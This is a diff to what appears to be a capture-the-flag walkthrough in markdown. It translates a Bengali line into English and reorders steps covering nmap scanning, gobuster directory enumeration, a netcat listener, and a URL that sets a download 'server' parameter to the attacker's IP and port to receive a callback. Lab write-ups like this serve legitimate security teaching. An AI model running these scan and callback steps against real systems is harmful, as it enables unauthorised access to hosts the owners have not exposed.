@@ -46,7 +46,8 @@ nmap -sS -sV -sC -vv -T5 10.16.64.80 -oN Scane.txt -A
 
 
 ### Directory Enumeration
-ওয়েব অ্যাপ্লিকেশনের লুকানো পাথগুলো খুঁজে বের করতে `gobuster` বা `ffuf` চালানো হয়:
+
+`gobuster` or `ffuf` are run to discover hidden paths in a web application:
 
 ```bash
 gobuster dir -u http://<TARGET_IP> -w /usr/share/wordlists/SecLists/Discovery/Web-Content/directory-list-lowercase-2.3-medium.txt -t 50
@@ -69,11 +70,12 @@ Start Netcat
 ```bash
 nc -lvnp 1234
 ```
-
-http Visit
+Perameter
 
 > You can see the perameter go to inspect(Q) of website page and click the Downloads options of website page and refresh the inspect(Q) then you will see the perameter
-```
+
+Http Visit
+
 ```bash
 http://10.48.177.46/download?server=192.168.128.231:1234&id=75482342
 ```
